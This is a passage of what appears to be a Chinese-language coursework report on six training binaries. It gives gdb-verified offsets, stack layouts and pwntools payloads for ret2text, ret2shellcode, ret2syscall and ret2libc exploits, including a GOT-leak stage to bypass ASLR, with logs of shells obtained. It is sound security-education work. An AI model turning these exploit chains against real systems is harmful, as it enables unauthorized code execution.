@@ -1,0 +1,269 @@
+<!-- ========================= 第 2 章 ========================= -->
+<h1>第 2 章　基础 ROP 复现与分析（6 题）</h1>
+<p class="small">本章所有偏移均来自 <code>gdb</code> 动态验证，而非仅看反编译；所有截图/输出均来自本机实测。</p>
+
+<h2>2.1 ret2text：返回到现成的 system("/bin/sh")</h2>
+<table>
+<tr><th style="width:15%">条件</th><th>内容</th></tr>
+<tr><td>保护</td><td>32 位 / Partial RELRO / <b>No Canary</b> / <b>NX enabled</b> / <b>No PIE</b></td></tr>
+<tr><td>漏洞点</td><td><code>main</code>：<code>lea eax,[esp+0x1c]; call gets</code> —— 无长度限制</td></tr>
+<tr><td>现成条件</td><td><code>secure()</code> 内含 <code>system("/bin/sh")</code>；<code>system@plt=0x8048490</code>，字符串 <code>/bin/sh=0x8048763</code></td></tr>
+<tr><td>目标</td><td>覆写 main 的返回地址为 <code>system@plt</code>，参数指向 <code>/bin/sh</code></td></tr>
+</table>
+
+<p><b>漏洞定位。</b>反编译/反汇编关键片段：</p>
+<pre>080486a7:  lea    eax,[esp+0x1c]      ; char buf[100]
+080486ae:  call   8048460 &lt;gets@plt&gt;  ; 无边界检查
+080486bf:  mov    eax,0x0
+080486c4:  leave                     ; mov esp,ebp; pop ebp
+080486c5:  ret                       ; pop eip  &lt;-- 被我们覆盖</pre>
+
+<p><b>偏移验证（动态）。</b>用 200 字节 cyclic 填充，程序在 <code>ret</code> 处崩溃：</p>
+<pre>$ gdb -q -batch -ex "run &lt; /tmp/pat.txt" -ex "info registers eip ebp" ./ret2text
+Program received signal SIGSEGV, Segmentation fault.
+0x62616164 in ?? ()
+eip            0x62616164
+ebp            0x62616163
+$ python3 -c "from pwn import *; print(cyclic_find(0x62616164))"
+112</pre>
+<div class="cap">图 2-1　ret2text 偏移为 <code>ebp-buf(0x6c)+4 = 112</code>，与课件一致</div>
+
+<table class="stack">
+<tr><td class="addr">低地址</td><td class="dim">buf[100] 填充 ……</td><td class="addr">esp+0x1c</td></tr>
+<tr><td class="addr"></td><td class="dim">对齐填充 + saved ebp（共 12 字节）</td><td class="addr">…</td></tr>
+<tr><td class="addr"></td><td class="hl">返回地址 → system@plt (0x8048490)</td><td class="addr">buf+112</td></tr>
+<tr><td class="addr"></td><td class="hl2">假返回地址 0xdeadbeef（system 不返回）</td><td class="addr">buf+116</td></tr>
+<tr><td class="addr"></td><td class="hl2">参数 1 → "/bin/sh" (0x8048763)</td><td class="addr">buf+120</td></tr>
+<tr><td class="addr">高地址</td><td class="dim">……</td><td class="addr"></td></tr>
+</table>
+
+<pre>payload = flat(
+    b"A" * 112,      # buf[100] + 对齐 + saved ebp
+    system_plt,      # 覆盖返回地址
+    0xDEADBEEF,      # system 的“返回地址”占位
+    bin_sh,          # cdecl：参数 1 位于 [esp+4]
+)</pre>
+
+<pre>[+] system@plt = 0x8048490   '/bin/sh' = 0x8048763   offset = 112
+[+] 成功拿到 shell，命令回显如上
+uid=1000(ghx) gid=1000(ghx) groups=1000(ghx),4(adm),24(cdrom),30(dip),46(plugdev),100(users),1001(docker)
+ghx
+/home/ghx/ex2A_repo/src/01_basic_rop/ret2text
+__PWNED__</pre>
+<div class="cap">图 2-2　ret2text 实测拿到 shell（脚本：<code>exp_ret2text.py</code>）</div>
+
+<div class="box blue">
+<b>要点：</b>ret2text 是「最省事」的利用——程序自己写了后门，攻击者只需把返回地址挪过去。它说明了一个关键事实：
+<b>只要控制 EIP/EIP 指向的代码满足调用约定，参数完全可以由攻击者从栈上伪造</b>。
+</div>
+
+<h2>2.2 ret2shellcode：把 shellcode 写进可执行缓冲区</h2>
+<table>
+<tr><th style="width:15%">条件</th><th>内容</th></tr>
+<tr><td>保护</td><td>32 位 / Partial RELRO / No Canary / No PIE；checksec：<b>Stack: Executable, RWX: Has RWX segments</b>（来自 <code>GNU_STACK RWE</code>）</td></tr>
+<tr><td>漏洞点</td><td><code>gets(buf)</code> 溢出；随后 <code>strncpy(buf2, buf, 0x64)</code>，<code>buf2 = 0x804a080</code>（.bss）</td></tr>
+<tr><td>目标</td><td>把 shellcode 放进 buf2，返回地址指向 buf2</td></tr>
+</table>
+
+<p><b>环境冲突与验证。</b>原始二进制只有两个 LOAD 段，数据段是 RW：</p>
+<pre>$ readelf -lW ret2shellcode | grep -E "LOAD|GNU_STACK"
+  LOAD  0x000000 0x08048000 0x08048000 0x00768 0x00768 R E 0x1000
+  LOAD  0x000f08 0x08049f08 0x08049f08 0x00128 0x001dc RW  0x1000
+  GNU_STACK 0x000000 0x00000000 0x00000000 0x00000 0x00000 RWE 0x10</pre>
+<p>直接跳到 buf2 会 SIGSEGV（NX）。<code>patch_rwx.py</code> 只把第二个 LOAD 的 <code>p_flags</code> 从 RW 改为 RWE，
+等价于恢复老 ld 的行为，原始文件保持不变：</p>
+<pre>$ python3 patch_rwx.py && readelf -lW ret2shellcode_rwx | grep LOAD
+[*] PT_LOAD#3: vaddr=0x8049f08 flags=RW -&gt; RWE
+[+] 已生成 ret2shellcode_rwx
+  LOAD ... R E 0x1000
+  LOAD ... RWE 0x1000        &lt;-- buf2 所在页现在可执行</pre>
+
+<table class="stack">
+<tr><td class="addr">低地址</td><td class="hl">shellcode（44 字节，<code>asm(shellcraft.i386.linux.sh())</code>）</td><td class="addr">buf</td></tr>
+<tr><td class="addr"></td><td class="dim">NOP 填充至 112 字节</td><td class="addr"></td></tr>
+<tr><td class="addr"></td><td class="hl2">返回地址 → buf2 = 0x804a080</td><td class="addr">buf+112</td></tr>
+<tr><td class="addr">高地址</td><td class="dim">……</td><td class="addr"></td></tr>
+</table>
+
+<pre>sc = asm(shellcraft.i386.linux.sh())
+assert b"\n" not in sc            # gets 遇 \n 截断
+payload = sc.ljust(112, b"\x90") + p32(0x0804A080)</pre>
+
+<pre>[+] shellcode 长度 = 44 bytes, 跳转目标 buf2 = 0x804a080
+[+] 成功拿到 shell
+uid=1000(ghx) ... __PWNED__</pre>
+<div class="cap">图 2-3　ret2shellcode 在 RWE 版二进制上实测成功</div>
+
+<div class="box amber">
+<b>如实记录：</b>这不是「脚本写得不对」，而是**内核行为随年代变化**。同一份 Exp 在原版二进制上必然 NX；
+在打了 RWE 补丁的副本上稳定成功。报告同时保留两种证据，避免助教复现时踩坑。
+</div>
+
+<h2>2.3 ret2syscall：无 system 时直接构造 execve</h2>
+<table>
+<tr><th style="width:15%">条件</th><th>内容</th></tr>
+<tr><td>保护</td><td>32 位 / 静态链接 / Partial RELRO / No Canary / NX / No PIE</td></tr>
+<tr><td>可用素材</td><td><code>.rodata</code> 中有 <code>"/bin/sh"</code>；大量 gadget（静态链接的好处）</td></tr>
+<tr><td>系统调用</td><td>i386：<code>eax=11</code>，<code>ebx=path</code>，<code>ecx=argv</code>，<code>edx=envp</code>，<code>int 0x80</code></td></tr>
+</table>
+
+<pre>$ ROPgadget --binary ret2syscall --only "pop|ret|int" | grep -E "pop eax ; ret$|pop edx ; pop ecx ; pop ebx ; ret$|int 0x80"
+0x080bb196 : pop eax ; ret
+0x0806eb90 : pop edx ; pop ecx ; pop ebx ; ret
+0x08049421 : int 0x80</pre>
+
+<table>
+<tr><th style="width:32%">gadget / 地址</th><th>作用</th></tr>
+<tr><td><code>pop eax; ret</code> @0x080bb196</td><td>设置系统调用号 eax=0xb</td></tr>
+<tr><td><code>pop edx; pop ecx; pop ebx; ret</code> @0x0806eb90</td><td>一次设置 edx/ecx/ebx</td></tr>
+<tr><td><code>int 0x80</code> @0x08049421</td><td>Ring3→Ring0，触发 execve</td></tr>
+</table>
+
+<pre>payload = flat(
+    b"A" * 112,
+    POP_EAX_RET, 0xB,                       # eax = 11
+    POP_EDX_ECX_EBX_RET, 0, 0, bin_sh,      # edx=0, ecx=0, ebx="/bin/sh"
+    INT_0X80,
+)</pre>
+<pre>[+] pop eax;ret=0x80bb196  pop edx;ecx;ebx;ret=0x806eb90  int 0x80=0x8049421
+[+] 成功拿到 shell
+uid=1000(ghx) ... __PWNED__</pre>
+<div class="cap">图 2-4　ret2syscall 通过 int 0x80 执行 execve 实测成功</div>
+
+<div class="box blue">
+<b>与 ret2libc 的分水岭：</b>ret2syscall 不依赖 libc，也不关心 GOT，只依赖「寄存器控制 + 系统调用入口」；
+代价是需要能控制 <code>eax/ebx/ecx/edx</code> 四个寄存器。这也解释了为什么 64 位下没有 <code>pop rdx</code> 时会需要 ret2csu。
+</div>
+
+<h2>2.4 ret2libc1：cdecl 栈帧与 system@plt</h2>
+<table>
+<tr><th style="width:15%">条件</th><th>内容</th></tr>
+<tr><td>保护</td><td>32 位 / 动态链接 / Partial RELRO / No Canary / NX / No PIE</td></tr>
+<tr><td>现成条件</td><td><code>system@plt = 0x8048460</code>；<code>.rodata</code> 中 <code>"/bin/sh" = 0x8048720</code></td></tr>
+<tr><td>关键约束</td><td><code>system</code> 不会正常返回，但仍要给它一个「返回地址」，否则参数会被错位</td></tr>
+</table>
+
+<p>rt2libc1 的意义在于理解 <b>cdecl 的栈布局</b>：函数通过 <code>ret</code> 进入后，<code>[esp]</code> 是返回地址，<code>[esp+4]</code> 才是第一个参数。
+因此「<code>system@plt</code> 后面紧跟 <code>/bin/sh</code>」是错的，必须先垫一个假返回地址：</p>
+
+<table class="stack">
+<tr><td class="addr"></td><td class="hl">system@plt = 0x8048460</td><td class="addr">[esp] ← ret 弹出</td></tr>
+<tr><td class="addr"></td><td class="dim">0xdeadbeef（system 的返回地址）</td><td class="addr">[esp+4]</td></tr>
+<tr><td class="addr"></td><td class="hl2">"/bin/sh" = 0x8048720</td><td class="addr">[esp+8] = 参数 1</td></tr>
+</table>
+
+<pre>payload = flat(b"A"*112, system_plt, 0xDEADBEEF, bin_sh)</pre>
+<pre>[+] system@plt = 0x8048460   '/bin/sh' = 0x8048720
+[+] 成功拿到 shell
+uid=1000(ghx) ... __PWNED__</pre>
+<div class="cap">图 2-5　ret2libc1 实测成功</div>
+
+<h2>2.5 ret2libc2：两种栈布局方案对比（本题重点）</h2>
+<table>
+<tr><th style="width:15%">条件</th><th>内容</th></tr>
+<tr><td>保护</td><td>32 位 / 动态链接 / NX / No Canary / No PIE</td></tr>
+<tr><td>素材</td><td>有 <code>system@plt(0x8048490)</code> 与 <code>gets@plt(0x8048460)</code>；<b>没有 <code>"/bin/sh"</code></b></td></tr>
+<tr><td>目标</td><td>先用 <code>gets</code> 把 <code>"/bin/sh"</code> 写入可写 <code>.bss</code>，再 <code>system</code></td></tr>
+</table>
+
+<h3>方案 A：堆栈平衡法（pop ebx; ret）</h3>
+<p><code>gets</code> 只有一个参数，但它在栈上占了 4 字节。<code>gets</code> 返回后，这个参数槽仍在栈顶，会顶掉 <code>system</code> 的返回地址位置。
+用 <code>pop ebx; ret</code>（0x804843d）正好「吃掉」它：</p>
+<table class="stack">
+<tr><td class="addr"></td><td class="hl">gets@plt</td><td class="addr">ret 目标</td></tr>
+<tr><td class="addr"></td><td class="hl2">pop ebx; ret</td><td class="addr">gets 的返回地址</td></tr>
+<tr><td class="addr"></td><td class="hl2">buf2（= 0x804a080）</td><td class="addr">gets 的参数 / 被 pop ebx 吃掉</td></tr>
+<tr><td class="addr"></td><td class="hl">system@plt</td><td class="addr">pop 后的 ret 目标</td></tr>
+<tr><td class="addr"></td><td class="dim">0xdeadbeef</td><td class="addr">system 的返回地址</td></tr>
+<tr><td class="addr"></td><td class="hl2">buf2</td><td class="addr">system 的参数</td></tr>
+</table>
+
+<h3>方案 B：栈槽复用法（不需要额外 gadget）</h3>
+<p>让 <code>gets</code> 的返回地址直接就是 <code>system@plt</code>：<code>gets</code> 的参数槽（buf2）在 <code>gets</code> 返回后正好变成
+<code>system</code> 的「返回地址」，而下一个 buf2 才是 <code>system</code> 的参数。因为 <code>system</code> 执行 <code>execve</code> 后不会返回，
+这个「假返回地址」无害。</p>
+<table class="stack">
+<tr><td class="addr"></td><td class="hl">gets@plt</td><td class="addr">ret 目标</td></tr>
+<tr><td class="addr"></td><td class="hl">system@plt</td><td class="addr">gets 的返回地址</td></tr>
+<tr><td class="addr"></td><td class="hl2">buf2</td><td class="addr">gets 的参数 → 之后成为 system 的假返回地址</td></tr>
+<tr><td class="addr"></td><td class="hl2">buf2</td><td class="addr">system 的参数 1</td></tr>
+</table>
+
+<table>
+<tr><th style="width:18%">对比项</th><th>方案 A（pop ebx 平衡）</th><th>方案 B（栈槽复用）</th></tr>
+<tr><td>Payload 长度</td><td>7 个 dword</td><td>6 个 dword（少一个）</td></tr>
+<tr><td>额外 gadget</td><td>需要 <code>pop ebx; ret</code></td><td>不需要</td></tr>
+<tr><td>适用前提</td><td>通用；即使 <code>system</code> 正常返回也不会立刻崩</td><td>依赖「被调函数不返回」（execve 成功后不会返回）</td></tr>
+<tr><td>可读性 / 稳健性</td><td><b>更稳健，推荐</b></td><td>更短，但语义巧妙、易错</td></tr>
+<tr><td>本机结果</td><td class="ok">✔ 拿到 shell</td><td class="ok">✔ 拿到 shell</td></tr>
+</table>
+
+<pre># 方案 A
+payload = flat(b"A"*112, gets_plt, pop_ebx_ret, BUF2, system_plt, 0xDEADBEEF, BUF2)
+io.sendline(payload); io.sendline(b"/bin/sh")
+# 方案 B
+payload = flat(b"A"*112, gets_plt, system_plt, BUF2, BUF2)
+io.sendline(payload); io.sendline(b"/bin/sh")</pre>
+
+<pre>[+] gets@plt=0x8048460 system@plt=0x8048490 pop_ebx;ret=0x804843d buf2=0x804a080
+[+] 成功拿到 shell   (uid=1000(ghx) ... __PWNED__)
+[+] gets@plt=0x8048460 system@plt=0x8048490 buf2=0x804a080
+[+] 成功拿到 shell   (uid=1000(ghx) ... __PWNED__)</pre>
+<div class="cap">图 2-6　两种方案均实测成功（<code>exp_ret2libc2_v1_pop.py</code> / <code>exp_ret2libc2_v2_reuse.py</code>）</div>
+
+<h2>2.6 ret2libc3：GOT 泄露、两阶段利用与偏移陷阱</h2>
+<table>
+<tr><th style="width:15%">条件</th><th>内容</th></tr>
+<tr><td>保护</td><td>32 位 / 动态链接 / Partial RELRO / No Canary / NX / No PIE；libc 开 ASLR</td></tr>
+<tr><td>缺少素材</td><td><b>既没有 system，也没有 "/bin/sh"</b>（只有 puts/gets/scanf）</td></tr>
+<tr><td>核心</td><td>两阶段：泄露 <code>puts</code> 真实地址 → 算 libc 基址 → 第二轮 <code>system("/bin/sh")</code></td></tr>
+</table>
+
+<h3>（1）PLT / GOT 延迟绑定</h3>
+<p>程序第一次调用 <code>puts</code> 时，<code>puts@plt</code> 先跳到 <code>puts@got</code>，此时 GOT 里还是「下一条 PLT 指令」的地址，
+于是把 <code>reloc_index</code> 压栈并跳到 <code>.plt[0]</code>，由 <code>_dl_runtime_resolve</code> 查表解析出真实地址，
+<b>回填 GOT</b> 后再调用。之后再次调用 <code>puts</code> 就直接走 GOT 里的真实地址。
+本实验正是利用「GOT 已被填好」这一点，把 <code>puts@got</code> 当作参数打印出来：</p>
+<pre>08048460 &lt;puts@plt&gt;:  jmp DWORD PTR ds:0x804a018    ; puts@got
+08048466:             push 0x0                       ; reloc_index
+0804846b:             jmp 0x8048370 &lt;.plt[0]&gt;</pre>
+
+<h3>（2）两阶段链条</h3>
+<table class="stack">
+<tr><td class="addr">低地址</td><td class="dim">padding 112</td><td class="addr"></td></tr>
+<tr><td class="addr"></td><td class="hl">puts@plt (0x8048460)</td><td class="addr">第一次 ret 目标</td></tr>
+<tr><td class="addr"></td><td class="hl2">main (0x8048618)</td><td class="addr">puts 返回后再次进入 main</td></tr>
+<tr><td class="addr"></td><td class="hl2">puts@got (0x804a018)</td><td class="addr">puts 的参数：&amp;puts@got</td></tr>
+</table>
+<p>随后 <code>libc_base = leak - libc.sym["puts"]</code>，第二轮再发：<code>padding + system + fake_ret + binsh</code>。</p>
+
+<pre>[+] 使用 libc: /lib32/libc.so.6
+[+] puts leak = 0xf7d558c0  libc_base = 0xf7cdf000
+[+] system = 0xf7d2e8d0  '/bin/sh' = 0xf7e9bde8
+[+] 成功拿到 shell
+uid=1000(ghx) ... __PWNED__</pre>
+<div class="cap">图 2-7　ret2libc3 两阶段泄露与利用实测成功</div>
+
+<h3>（3）踩坑：第二次进入 main 的偏移是 104，不是 112</h3>
+<p>把 <code>main</code> 作为第一阶段的返回目标后，第二轮用 112 覆盖会直接崩溃。原因在 main 的序言：</p>
+<pre>08048648: push ebp
+08048649: mov  ebp, esp
+0804864b: and  esp, 0xfffffff0     ; 栈指针对齐到 16 字节
+0804864e: add  esp, 0xffffff80
+080486a7: lea  eax, [esp+0x1c]     ; buf 相对“对齐后的 esp”定位</pre>
+<p>缓冲区到 saved ebp 的距离取决于<b>进入 main 时 esp 的对齐状态</b>：第一次由 <code>__libc_start_main</code> 正常调用时偏移是 112；
+第二次由我们自己 <code>ret</code> 进 main 时对齐差 8 字节，偏移变成 <b>104</b>。实测验证（发送不同长度直到命中）：</p>
+<pre>offset=100 -&gt; SIGSEGV    offset=104 -&gt; SHELL ✔    offset=108/112/116/120 -&gt; SIGSEGV</pre>
+<div class="box amber">
+<b>结论：</b>偏移必须动态确认。脚本默认 <code>STAGE2_OFFSET=104</code>，并支持环境变量覆盖；换 libc/换加载器时只需重跑一次就能重新标定。
+</div>
+
+<h3>（4）没有本地 libc 怎么办：三种工程化思路</h3>
+<table>
+<tr><th style="width:18%">方法</th><th>思路</th><th>优点 / 局限</th></tr>
+<tr><td><code>ldd</code> / 容器复现</td><td>直接读运行环境真实 libc（本实验采用）</td><td>最准确；要求能接触目标环境</td></tr>
+<tr><td>LibcSearcher</td><td>按泄露函数地址末 12 位在数据库中搜候选 libc</td><td>无需目标 libc；候选可能不唯一，需要人工排除</td></tr>
+<tr><td>DynELF / 多函数泄露</td><td>用 <code>write/puts</code> 反复泄露多个符号，在线解析</td><td>无需本地 libc；交互轮次多、脚本复杂</td></tr>
+</table>
+<p>本题脚本还保留了题目自带的 <code>libc.so.6.orig</code>（glibc 2.23）用于对照，并验证了「用旧 libc 偏移打新环境会失败」——
+这就是为什么要用 <code>ldd</code> 动态取 libc。</p>
